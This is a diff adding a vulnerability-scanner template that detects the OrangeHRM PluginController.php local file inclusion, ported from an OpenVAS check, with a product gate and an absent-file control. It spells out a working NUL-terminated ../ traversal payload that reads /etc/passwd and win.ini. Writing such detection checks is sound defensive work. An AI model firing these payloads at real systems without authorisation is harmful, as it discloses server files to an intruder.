@@ -1,0 +1,136 @@
+# OrangeHRM plugins/PluginController.php — local file inclusion (path parameter, 2.6.3 and earlier)
+#
+# PluginController.php includes the file named by the path parameter without filtering; a long ..%2f path ending in
+# a NUL byte reads any local file the web server can read.
+#
+# Detection (QoD 75, non-intrusive: read-only GET requests). For each of the web root, /orangehrm and /hrm:
+#   1. Gate: {dir}/login.php answers 200 and mentions "OrangeHRM"; otherwise the directory is skipped.
+#   2. Control: plugins/PluginController.php?path=<15 x ..%2f>etc/<random>%00 (a file that does not exist) must not
+#      return a passwd line or a win.ini section; an unanswered control skips the directory.
+#   3. GET the same path ending in etc/passwd (and windows/win.ini) sent verbatim over a raw socket (an HTTP client
+#      would rewrite the path): a reply with root:x:0:0 (or [fonts]) is the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_orangehrm_lfi_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: the product gate and the absent-file control, so a server returning a canned file for
+# every name is discarded; the NVT needs a prior detection of the application.
+uid: c359dfe1-8347-4d4e-ad4e-cde8a884c832
+name: "OrangeHRM PluginController.php path parameter local file inclusion"
+description: |
+  Detects the local file inclusion in plugins/PluginController.php of OrangeHRM 2.6.3 and earlier.
+
+  For the web root and the /orangehrm and /hrm directories, the test checks that the login page belongs to
+  OrangeHRM, then requests plugins/PluginController.php with a ..%2f path in the path parameter to a file that does
+  not exist as a control, then with a path to /etc/passwd and windows/win.ini ending in a NUL byte. The finding is
+  reported when only the real file paths return the content of the file (a root entry, or the [fonts] section). The
+  test only reads files.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [orangehrm, lfi, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/orangehrm", "/hrm"]
+
+  - id: init-gate2x
+    action: set_var
+    var_name: gate2
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ini
+    action: set_var
+    var_name: ini
+    var_value: {connected: false, banner: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false, ready: false}
+
+  - id: gate-index
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/login.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: gate2
+
+  - id: gate-check
+    action: script
+    store_as: res
+    code: |
+      let ok = |r| { r.status == 200 && type_of(r.body) == "string" && ereg("OrangeHRM", r.body) };
+      #{ ok: false, ready: ok.call(gate2) }
+
+  - id: rand
+    action: script
+    store_as: rnd
+    condition: "res.ready"
+    code: |
+      "noctis" + rand_hex(8)
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "res.ready"
+    send: "GET {{dir}}/plugins/PluginController.php?path=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/{{rnd}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
+    send: "GET {{dir}}/plugins/PluginController.php?path=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: read-ini
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
+    send: "GET {{dir}}/plugins/PluginController.php?path=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fwindows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ini
+
+  - id: check
+    action: script
+    store_as: res
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
+    code: |
+      let body = |r| { if type_of(r.banner) == "string" { r.banner } else { "" } };
+      let hit = |r| { ereg("root:.*:0:0", body.call(r)) || stridx(body.call(r), "[fonts]") >= 0 };
+      #{ ok: (hit.call(pw) || hit.call(ini)) && !hit.call(ctl), ready: true }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "OrangeHRM PluginController.php path parameter local file inclusion"
+        description: "{{dir}}/plugins/PluginController.php (path=...) returned the content of a local file for a ../ path in its path parameter (root entry of /etc/passwd or the [fonts] section of win.ini), and nothing for a file that does not exist: any file readable by the web server can be disclosed."
+        remediation: "Upgrade OrangeHRM to a release later than 2.6.3; the path parameter of PluginController.php must be validated."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/plugins/PluginController.php?path=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd%00 on port {{port}} returned the content of a local file; a nonexistent file did not"
+      stop: true
